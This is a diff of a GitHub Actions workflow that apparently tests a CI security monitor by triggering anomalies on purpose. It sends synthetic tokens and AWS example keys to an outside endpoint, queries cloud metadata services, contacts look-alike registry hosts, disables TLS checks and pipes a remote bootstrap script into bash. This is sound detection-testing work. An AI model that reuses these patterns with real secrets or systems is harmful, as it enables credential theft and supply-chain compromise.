@@ -2,18 +2,32 @@ name: NEW ANOMALY TEST
 
 on:
   workflow_dispatch:
+    inputs:
+      run_large_download:
+        description: "Download the optional 1 GB test file"
+        type: boolean
+        default: false
+      run_reviewed_fixture:
+        description: "Run tests/security-fixtures/reviewed.sh if present"
+        type: boolean
+        default: false
 
 permissions:
   checks: write
-  contents: write
+  contents: read
   packages: read
 
 jobs:
-  python-application-build:
+  anomaly-cases:
     runs-on: ubuntu-latest
-    name: Run build with anomalies
+    name: Run build with anomaly edge cases
+    timeout-minutes: 30
 
     env:
+      IR_TOKEN: ${{ secrets.IR_TOKEN }}
+      PSE_TEST_ENDPOINT: ${{ vars.PSE_TEST_ENDPOINT }}
+      RUN_LARGE_DOWNLOAD: ${{ inputs.run_large_download }}
+      RUN_REVIEWED_FIXTURE: ${{ inputs.run_reviewed_fixture }}
       PIP_DISABLE_PIP_VERSION_CHECK: "1"
       PIP_DEFAULT_TIMEOUT: "20"
       PIP_RETRIES: "0"
@@ -27,22 +41,21 @@ jobs:
         timeout-minutes: 5
         run: |
           set -euo pipefail
-
           curl -sSf -H "x-api-key: ${IR_TOKEN}" \
             "https://app.dev.invisirisk.com/ingestionapi/v1/pse/bootstrap" \
             | bash > /tmp/pse-bootstrap.log 2>&1
-
           echo "PSE bootstrap completed"
 
-      - uses: actions/checkout@v4
+      - name: Checkout repository
         continue-on-error: true
+        uses: actions/checkout@v4
         with:
           persist-credentials: false
 
-      - name: Use Python
+      - name: Setup Python
         id: setup-python
         continue-on-error: true
-        uses: actions/setup-python@v4
+        uses: actions/setup-python@v5
         with:
           python-version: "3.13"
 
@@ -51,7 +64,7 @@ jobs:
         env:
           PYTHON_PATH: ${{ steps.setup-python.outputs.python-path }}
         run: |
-          if [ -n "$PYTHON_PATH" ] && [ -x "$PYTHON_PATH" ]; then
+          if [ -n "${PYTHON_PATH:-}" ] && [ -x "$PYTHON_PATH" ]; then
             dirname "$PYTHON_PATH" >> "$GITHUB_PATH"
             "$PYTHON_PATH" --version
           else
@@ -62,107 +75,175 @@ jobs:
       # PACKAGE ANOMALIES
       # ==========================================
 
-      - name: Install baseline package
+      - name: Success baseline - install pinned package
         continue-on-error: true
         run: python -m pip install requests==2.32.3
 
-      - name: Install downgraded package
+      - name: Package version downgrade
         continue-on-error: true
         run: python -m pip install --no-cache-dir requests==2.31.0
 
-      - name: Download from unexpected package source
+      - name: Pre-release package version
         continue-on-error: true
         run: |
-          python -m pip download \
-            --no-cache-dir \
-            --no-deps \
-            --only-binary=:all: \
-            --index-url https://test.pypi.org/simple/ \
-            sampleproject
+          mkdir -p /tmp/pse-package-tests
+          python -m pip download --no-deps --pre \
+            --dest /tmp/pse-package-tests requests==2.34.0.dev1
 
-      - name: Install typosquatted package metadata
+      - name: Test PyPI package source
         continue-on-error: true
         run: |
-          curl --max-time 20 -k -O \
-            https://files.pythonhosted.org/packages/83/5c/0627be4c9976d56b1217cb5187b7504e7fd7d3503f8bfd312a04077bd4f7/requestss-7.2.0-py2.py3-none-any.whl.metadata
+          python -m pip download --no-cache-dir --no-deps --only-binary=:all: \
+            --index-url https://test.pypi.org/simple/ sampleproject
 
-      - name: Fetch package from alternate registry
+      - name: Test PyPI alternate package source
         continue-on-error: true
         run: |
-          python -m pip download \
-            --no-cache-dir \
-            --no-deps \
-            --only-binary=:all: \
-            boto3==1.4.0 \
-            --index-url https://test.pypi.org/simple/
+          python -m pip download --no-cache-dir --no-deps --only-binary=:all: \
+            --index-url https://test.pypi.org/simple/ boto3==1.4.0
+
+      - name: Nonexistent package
+        continue-on-error: true
+        run: |
+          python -m pip download --no-deps pse-nonexistent-test-package-123456789
+
+      - name: Nonexistent package version
+        continue-on-error: true
+        run: |
+          python -m pip download --no-deps requests==0.0.0
 
       - name: Package checksum mismatch
         continue-on-error: true
         run: |
           echo "requests==2.31.0 --hash=sha256:$(printf '%064d' 0)" \
             > /tmp/checksum-test.txt
+          python -m pip download --no-deps --no-cache-dir \
+            --require-hashes -r /tmp/checksum-test.txt
 
-          python -m pip download \
-            --no-deps \
-            --no-cache-dir \
-            --require-hashes \
-            -r /tmp/checksum-test.txt
-
-      - name: Request nonexistent package
+      - name: Package metadata with look-alike name
         continue-on-error: true
         run: |
-          python -m pip download \
-            --no-deps \
-            pse-nonexistent-test-package-123456789
+          curl --max-time 20 -fsSL -o /tmp/pse-requestss.metadata \
+            "https://files.pythonhosted.org/packages/83/5c/0627be4c9976d56b1217cb5187b7504e7fd7d3503f8bfd312a04077bd4f7/requestss-7.2.0-py2.py3-none-any.whl.metadata"
 
-      - name: Fetch package registry metadata
+      - name: npm registry metadata
         continue-on-error: true
         run: |
-          curl --max-time 20 \
+          curl --max-time 20 -fsSL -o /tmp/pse-npm-express.json \
             https://registry.npmjs.org/express
 
+      - name: npm pre-release metadata
+        continue-on-error: true
+        run: |
+          curl --max-time 20 -fsSL -o /tmp/pse-npm-prerelease.json \
+            https://registry.npmjs.org/typescript/5.6.1-rc
+
+      - name: Unencrypted package registry request
+        continue-on-error: true
+        run: |
+          curl --max-time 20 -sS -o /dev/null http://pypi.org/simple/requests/
+
       # ==========================================
-      # NETWORK ANOMALIES
+      # NETWORK DESTINATION ANOMALIES
       # ==========================================
 
       - name: Contact new endpoint
         continue-on-error: true
-        run: curl --max-time 20 http://example.com/test
+        run: curl --max-time 20 -sS -o /dev/null http://example.com/test
 
       - name: Unencrypted HTTP request
         continue-on-error: true
-        run: curl --max-time 20 http://example.com
+        run: curl --max-time 20 -sS -o /dev/null http://example.com/
 
-      - name: Run unusual command
+      - name: Non-standard port
         continue-on-error: true
         run: |
-          wget --timeout=20 --tries=1 \
-            https://www.w3.org/TR/PNG/iso_8859-1.txt
+          curl --max-time 8 -sS -o /dev/null http://example.com:8080/pse-test
 
-      - name: Make cURL request
+      - name: Raw IP destination
         continue-on-error: true
         run: |
-          curl --max-time 20 \
-            https://package-registry.free.beeceptor.com/packages
+          curl --max-time 2 -sS -o /dev/null http://127.0.0.1:9/pse-test
 
-      - name: Unusual User Agent
+      - name: Cloud metadata - AWS path without credentials
         continue-on-error: true
         run: |
-          curl --max-time 20 \
+          curl --max-time 2 -sS -o /dev/null \
+            http://169.254.169.254/latest/meta-data/instance-id
+
+      - name: Cloud metadata - GCP hostname without credentials
+        continue-on-error: true
+        run: |
+          curl --max-time 2 -sS -o /dev/null \
+            -H "Metadata-Flavor: Google" \
+            http://metadata.google.internal/computeMetadata/v1/instance/hostname
+
+      - name: Look-alike package and source hosts
+        continue-on-error: true
+        run: |
+          for host in \
+            pypl.org \
+            githuh.com \
+            registry.npmjs.co \
+            registry-npmjs.org \
+            files.pythonhosted.co \
+            githubusercontent.co; do
+            curl --max-time 8 -sS -o /dev/null "https://${host}/" || true
+          done
+
+      - name: Public IP lookup services
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null https://ipinfo.io/json || true
+          curl --max-time 10 -sS -o /dev/null https://api.ipify.org/ || true
+          curl --max-time 10 -sS -o /dev/null https://ifconfig.me/ip || true
+
+      - name: Tor exit check
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null https://check.torproject.org/api/ip
+
+      - name: Mining pool website - no mining performed
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null https://supportxmr.com/
+
+      - name: DNS-over-HTTPS query
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null \
+            -H "accept: application/dns-json" \
+            "https://cloudflare-dns.com/dns-query?name=pse-anomaly-test.example.com&type=A"
+
+      - name: Request-capture webhook with synthetic data
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null -G \
+            --data-urlencode "pse_test=network-anomaly" \
+            "https://webhook.site/00000000-0000-0000-0000-000000000000"
+
+      - name: Link shortener
+        continue-on-error: true
+        run: |
+          curl --max-time 10 -sS -o /dev/null https://tinyurl.com/invisirisk
+
+      - name: Unusual user agent
+        continue-on-error: true
+        run: |
+          curl --max-time 20 -sS -o /dev/null \
             -A "PSE-Anomaly-Test-Client/1.0" \
             https://httpbin.org/user-agent
 
-      - name: HTTP redirect
+      - name: HTTP redirects
         continue-on-error: true
         run: |
-          curl --max-time 20 -L \
-            https://httpbin.org/redirect/3
+          curl --max-time 20 -sSL -o /dev/null https://httpbin.org/redirect/3
+          curl --max-time 20 -sS -o /dev/null \
+            https://httpbin.org/relative-redirect/2
+          curl --max-time 20 -sS -o /dev/null \
+            https://httpbin.org/relative-redirect/1
 
-      - name: DNS lookup
-        continue-on-error: true
-        run: getent hosts example.com
-
-      - name: Repeated outbound requests
+      - name: Repeated outbound requests with varying query strings
         continue-on-error: true
         run: |
           for i in $(seq 1 5); do
@@ -174,123 +255,164 @@ jobs:
       # HTTP METHOD POLICIES
       # ==========================================
 
-      - name: Unauthorized POST action
+      - name: POST data to outside service
         continue-on-error: true
         run: |
-          curl --max-time 20 -X POST \
+          curl --max-time 20 -sS -o /dev/null -X POST \
             https://httpbin.org/post \
             -H "Content-Type: application/json" \
             -d '{"test":"pse-post-policy"}'
 
-      - name: Unauthorized PUT action
+      - name: PUT data to outside service
         continue-on-error: true
         run: |
-          curl --max-time 20 -X PUT \
+          curl --max-time 20 -sS -o /dev/null -X PUT \
             https://httpbin.org/put \
             -H "Content-Type: application/json" \
             -d '{"test":"pse-put-policy"}'
 
-      - name: Unauthorized PATCH action
+      - name: PATCH data to outside service
         continue-on-error: true
         run: |
-          curl --max-time 20 -X PATCH \
+          curl --max-time 20 -sS -o /dev/null -X PATCH \
             https://httpbin.org/patch \
             -H "Content-Type: application/json" \
             -d '{"test":"pse-patch-policy"}'
 
-      - name: Unauthorized DELETE action
+      - name: DELETE method
         continue-on-error: true
         run: |
-          curl --max-time 20 -X DELETE \
+          curl --max-time 20 -sS -o /dev/null -X DELETE \
             https://httpbin.org/delete
 
-      - name: HTTP OPTIONS request
+      - name: OPTIONS method
         continue-on-error: true
         run: |
-          curl --max-time 20 -X OPTIONS \
+          curl --max-time 20 -sS -o /dev/null -X OPTIONS \
             https://httpbin.org/get
 
-      - name: HTTP HEAD request
+      - name: HEAD method
         continue-on-error: true
         run: |
-          curl --max-time 20 -I \
-            https://example.com
+          curl --max-time 20 -sSI -o /dev/null https://example.com
 
       # ==========================================
-      # HTTP RESPONSE ANOMALIES
+      # HTTP RESPONSE AND TLS EDGE CASES
       # ==========================================
 
       - name: HTTP 401 Unauthorized
         continue-on-error: true
-        run: |
-          curl --max-time 20 -f \
-            https://httpbin.org/status/401
+        run: curl --max-time 20 -sS -o /dev/null -f https://httpbin.org/status/401
 
       - name: HTTP 403 Forbidden
         continue-on-error: true
-        run: |
-          curl --max-time 20 -f \
-            https://httpbin.org/status/403
+        run: curl --max-time 20 -sS -o /dev/null -f https://httpbin.org/status/403
 
       - name: HTTP 404 Not Found
         continue-on-error: true
-        run: |
-          curl --max-time 20 -f \
-            https://httpbin.org/status/404
+        run: curl --max-time 20 -sS -o /dev/null -f https://httpbin.org/status/404
+
+      - name: HTTP 429 Rate Limited
+        continue-on-error: true
+        run: curl --max-time 20 -sS -o /dev/null -f https://httpbin.org/status/429
 
       - name: HTTP 500 Internal Server Error
         continue-on-error: true
+        run: curl --max-time 20 -sS -o /dev/null -f https://httpbin.org/status/500
+
+      - name: Self-signed TLS certificate
+        continue-on-error: true
         run: |
-          curl --max-time 20 -f \
-            https://httpbin.org/status/500
+          curl --max-time 15 -sS -o /dev/null https://self-signed.badssl.com/
+
+      - name: Expired TLS certificate
+        continue-on-error: true
+        run: |
+          curl --max-time 15 -sS -o /dev/null https://expired.badssl.com/
+
+      - name: TLS verification disabled
+        continue-on-error: true
+        run: |
+          curl --max-time 15 -skS -o /dev/null https://self-signed.badssl.com/
 
       # ==========================================
       # SECRET LEAK POLICY TESTS
-      # Synthetic credentials only
+      # Synthetic credentials only; sent only to PSE_TEST_ENDPOINT.
       # ==========================================
 
-      - name: Secret Leak Policy - Request Body
+      - name: Secret in request body
         continue-on-error: true
         run: |
           if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
             echo "PSE_TEST_ENDPOINT is not configured. Skipping."
             exit 0
           fi
-
           FAKE_TOKEN="ghp_$(openssl rand -hex 18)"
-
-          curl --max-time 20 -X POST \
+          curl --max-time 20 -sS -o /dev/null -X POST \
             "$PSE_TEST_ENDPOINT" \
             -H "Content-Type: application/json" \
             -d "{\"GH\":\"${FAKE_TOKEN}\"}"
 
-      - name: Secret Leak Policy - Query Parameter
+      - name: Secret in query parameter
         continue-on-error: true
         run: |
           if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
             echo "PSE_TEST_ENDPOINT is not configured. Skipping."
             exit 0
           fi
-
           FAKE_TOKEN="ghp_$(openssl rand -hex 18)"
-
-          curl --max-time 20 -G \
+          curl --max-time 20 -sS -o /dev/null -G \
             "$PSE_TEST_ENDPOINT" \
             --data-urlencode "GH=${FAKE_TOKEN}"
 
-      - name: Secret Leak Policy - Authorization Header
+      - name: Secret in authorization header
         continue-on-error: true
         run: |
           if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
             echo "PSE_TEST_ENDPOINT is not configured. Skipping."
             exit 0
           fi
-
           FAKE_TOKEN="ghp_$(openssl rand -hex 18)"
-
-          curl --max-time 20 \
+          curl --max-time 20 -sS -o /dev/null \
             "$PSE_TEST_ENDPOINT" \
             -H "Authorization: Bearer ${FAKE_TOKEN}"
+
+      - name: Secret in cookie header
+        continue-on-error: true
+        run: |
+          if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
+            echo "PSE_TEST_ENDPOINT is not configured. Skipping."
+            exit 0
+          fi
+          FAKE_TOKEN="ghp_$(openssl rand -hex 18)"
+          curl --max-time 20 -sS -o /dev/null \
+            "$PSE_TEST_ENDPOINT" \
+            -H "Cookie: session=${FAKE_TOKEN}"
+
+      - name: Base64-encoded secret in query string
+        continue-on-error: true
+        run: |
+          if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
+            echo "PSE_TEST_ENDPOINT is not configured. Skipping."
+            exit 0
+          fi
+          FAKE_TOKEN="ghp_$(openssl rand -hex 18)"
+          PAYLOAD="$(printf '{"GH":"%s"}' "$FAKE_TOKEN" | base64 -w0)"
+          curl --max-time 20 -sS -o /dev/null -G \
+            "$PSE_TEST_ENDPOINT" \
+            --data-urlencode "payload=${PAYLOAD}"
+
+      - name: AWS example credentials in request body
+        continue-on-error: true
+        run: |
+          if [ -z "${PSE_TEST_ENDPOINT:-}" ]; then
+            echo "PSE_TEST_ENDPOINT is not configured. Skipping."
+            exit 0
+          fi
+          curl --max-time 20 -sS -o /dev/null -X POST \
+            "$PSE_TEST_ENDPOINT" \
+            -H "Content-Type: application/json" \
+            -d '{"aws_access_key_id":"AKIAIOSFODNN7EXAMPLE","aws_secret_access_key":"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"}'
 
       # ==========================================
       # MIME TYPE AND CONTENT POLICIES
@@ -299,90 +421,96 @@ jobs:
       - name: MIME Type Policy - Binary
         continue-on-error: true
         run: |
-          curl --max-time 20 \
-            -o /tmp/pse-binary-test.bin \
+          curl --max-time 20 -sS -o /tmp/pse-binary-test.bin \
             https://httpbin.org/bytes/65536
 
       - name: MIME Type Policy - XML
         continue-on-error: true
-        run: |
-          curl --max-time 20 \
-            https://httpbin.org/xml
+        run: curl --max-time 20 -sS -o /tmp/pse-test.xml https://httpbin.org/xml
 
       - name: MIME Type Policy - HTML
         continue-on-error: true
-        run: |
-          curl --max-time 20 \
-            https://httpbin.org/html
+        run: curl --max-time 20 -sS -o /tmp/pse-test.html https://httpbin.org/html
 
       - name: MIME Type Policy - Image
         continue-on-error: true
         run: |
-          curl --max-time 20 \
-            -o /tmp/pse-test.png \
+          curl --max-time 20 -sS -o /tmp/pse-test.png \
             https://httpbin.org/image/png
+
+      - name: MIME Type Policy - JSON
+        continue-on-error: true
+        run: curl --max-time 20 -sS -o /tmp/pse-test.json https://httpbin.org/json
 
       - name: Content length download
         continue-on-error: true
         run: |
-          curl --max-time 30 \
-            -o /tmp/pse-content-test.bin \
+          curl --max-time 30 -sS -o /tmp/pse-content-test.bin \
             https://httpbin.org/bytes/102400
 
       - name: Large content length download
         continue-on-error: true
+        timeout-minutes: 3
         run: |
-          if [ "${RUN_LARGE_DOWNLOAD:-false}" != "true" ]; then
+          if [ "${RUN_LARGE_DOWNLOAD}" != "true" ]; then
             echo "Large download test disabled."
             exit 0
           fi
-
-          curl --max-time 120 \
-            -o /tmp/pse-large-download.bin \
+          curl --max-time 120 -sS -o /tmp/pse-large-download.bin \
             https://nbg1-speed.hetzner.com/1GB.bin
-
           rm -f /tmp/pse-large-download.bin
 
+      - name: Download and execute through shell
+        continue-on-error: true
+        run: |
+          printf '#!/bin/sh\necho "PSE local test fixture"\n' \
+            > /tmp/pse-install-fixture.sh
+          curl --max-time 10 -sS -o /dev/null https://example.com/ || true
+          sh /tmp/pse-install-fixture.sh
+
       # ==========================================
-      # FILE AND PROCESS ANOMALIES
+      # FILE, PROCESS AND BUILD ANOMALIES
       # ==========================================
 
       - name: Create unexpected file
         continue-on-error: true
         run: |
           echo "Suspicious content" > suspicious2.txt
+          cat suspicious2.txt
 
       - name: Create unexpected executable
         continue-on-error: true
         run: |
           printf '#!/bin/bash\necho "PSE test fixture"\n' \
             > /tmp/pse-test-script.sh
-
           chmod +x /tmp/pse-test-script.sh
 
       - name: Execute unexpected script
         continue-on-error: true
         run: bash /tmp/pse-test-script.sh
 
-      - name: Execute reviewed security test fixture
+      - name: Execute reviewed security fixture
         continue-on-error: true
         run: |
-          if [ "${RUN_REVIEWED_TEST_SCRIPT:-false}" != "true" ]; then
-            echo "Security test fixture disabled."
+          if [ "${RUN_REVIEWED_FIXTURE}" != "true" ]; then
+            echo "Reviewed fixture disabled."
             exit 0
           fi
+          if [ ! -f tests/security-fixtures/reviewed.sh ]; then
+            echo "tests/security-fixtures/reviewed.sh not found."
+            exit 0
+          fi
+          bash tests/security-fixtures/reviewed.sh
 
-          bash run_malicious_scripts.sh
-
-      - name: Simulate long-running task
+      - name: Simulated long-running task
         continue-on-error: true
         run: sleep 30
 
       # ==========================================
-      # NORMAL BUILD ACTIVITY
+      # NORMAL ACTIVITY INSIDE THE ANOMALY BUILD
       # ==========================================
 
-      - name: Install dependencies
+      - name: Install project dependencies
         continue-on-error: true
         run: |
           if [ -f requirements.txt ]; then
@@ -394,6 +522,69 @@ jobs:
       # ==========================================
       # PSE CLEANUP
       # ==========================================
+
+      - name: PSE cleanup
+        if: always()
+        continue-on-error: true
+        run: pse-data-collector cleanup
+
+  success-case:
+    runs-on: ubuntu-latest
+    name: Run clean success case
+    needs: anomaly-cases
+    timeout-minutes: 15
+
+    env:
+      IR_TOKEN: ${{ secrets.IR_TOKEN }}
+      PIP_DISABLE_PIP_VERSION_CHECK: "1"
+      PIP_DEFAULT_TIMEOUT: "20"
+      PIP_RETRIES: "0"
+
+    steps:
+      - name: Setup PSE
+        timeout-minutes: 5
+        run: |
+          set -euo pipefail
+          curl -sSf -H "x-api-key: ${IR_TOKEN}" \
+            "https://app.dev.invisirisk.com/ingestionapi/v1/pse/bootstrap" \
+            | bash > /tmp/pse-bootstrap.log 2>&1
+          echo "PSE bootstrap completed"
+
+      - name: Checkout repository
+        uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.13"
+
+      - name: Install pinned dependency from production registry
+        run: python -m pip install requests==2.32.3
+
+      - name: Run local Python checks
+        run: |
+          python - <<'PY'
+          import hashlib
+          import json
+
+          payload = {"test": "success-case"}
+          encoded = json.dumps(payload, sort_keys=True).encode()
+          assert hashlib.sha256(encoded).hexdigest()
+          print("Local checks passed")
+          PY
+
+      - name: Compile checked-out Python files
+        run: |
+          if [ -d src ]; then
+            python -m compileall -q src
+          else
+            echo "No src directory."
+          fi
+
+      - name: Success case completed
+        run: echo "Success case completed without intentional anomalies."
 
       - name: PSE cleanup
         if: always()
